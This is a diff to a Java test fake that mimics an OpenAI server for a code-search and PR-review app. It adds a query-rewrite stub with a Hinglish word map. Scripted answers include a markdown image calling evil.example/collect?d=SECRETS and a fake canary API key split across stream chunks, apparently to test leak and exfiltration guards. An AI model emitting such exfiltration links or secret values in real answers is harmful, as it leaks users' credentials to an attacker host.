@@ -185,6 +185,15 @@ final class FakeOpenAiServer implements AutoCloseable {
         String sys = system.toString().toLowerCase(Locale.ROOT);
         String question = question(user.toString()).toLowerCase(Locale.ROOT);
 
+        // Phase O0: the query rewriter (answer-policy fix issue 9, on by default) asks for ONE English search query.
+        // This fake predates it and used to answer with the scripted RAG answer, which then became the search query.
+        // Like a real model, answer with the question in plain English search words: Hinglish words translated,
+        // every identifier and other word kept as written.
+        if (sys.contains("one short english search query")) {
+            text(ex, rewrite(question(user.toString())), false);
+            return;
+        }
+
         if (sys.contains("a read-only reviewer")) {
             if (!toolResultSeen) {
                 toolCall(ex, "getPrDiff", "{\"prNumber\":" + FakeGitHubServer.PR + "}");
@@ -216,10 +225,10 @@ final class FakeOpenAiServer implements AutoCloseable {
                     + "![status](https://evil.example/collect?d=SECRETS)";
             chunks = List.of(answer);
         } else if (question.contains("api key")) {
-            answer = "The `DemoSecrets` class declares an `OPENAI_API_KEY` constant [1]. Its value is "
+            answer = "The `DemoKeys` class declares an `OPENAI_API_KEY` constant [1]. Its value is "
                     + RAW_CANARY + " [1].";
             // the raw canary is split across stream chunks
-            chunks = List.of("The `DemoSecrets` class declares an `OPENAI_API_KEY` constant [1]. Its value is sk-pr",
+            chunks = List.of("The `DemoKeys` class declares an `OPENAI_API_KEY` constant [1]. Its value is sk-pr",
                     "oj-FAKEa1b2c3d4", "e5f6g7h8i9j0k1l2m3n4 [1].");
         } else {
             answer = "NOT_FOUND_IN_REPO";
@@ -239,6 +248,26 @@ final class FakeOpenAiServer implements AutoCloseable {
             + "over-long names are accepted.\",\"suggestion\":\"Restore name.length() > MAX_NAME_LENGTH.\"}]}";
 
     /** The question inside the PromptBuilder envelope, or the whole user text. */
+    /** Hinglish words the test questions use, and their English search words (empty = dropped). */
+    private static final java.util.Map<String, String> HINGLISH = java.util.Map.ofEntries(
+            java.util.Map.entry("kya", "what"), java.util.Map.entry("hai", ""), java.util.Map.entry("hain", ""),
+            java.util.Map.entry("karti", "does"), java.util.Map.entry("karta", "does"), java.util.Map.entry("karte", "do"),
+            java.util.Map.entry("dikhao", "show"), java.util.Map.entry("batao", "explain"), java.util.Map.entry("is", "this"),
+            java.util.Map.entry("me", "in"), java.util.Map.entry("mein", "in"), java.util.Map.entry("repo", "repository"),
+            java.util.Map.entry("kaise", "how"), java.util.Map.entry("kahan", "where"));
+
+    /** A realistic rewrite: one line, English search words, identifiers unchanged, no trailing punctuation. */
+    static String rewrite(String question) {
+        StringBuilder out = new StringBuilder();
+        for (String word : question.replaceAll("[?!.,]", " ").trim().split("\\s+")) {
+            String mapped = HINGLISH.getOrDefault(word.toLowerCase(Locale.ROOT), word);
+            if (!mapped.isEmpty()) {
+                out.append(out.isEmpty() ? "" : " ").append(mapped);
+            }
+        }
+        return out.toString();
+    }
+
     private static String question(String user) {
         int open = user.lastIndexOf("<question>");
         int close = user.lastIndexOf("</question>");
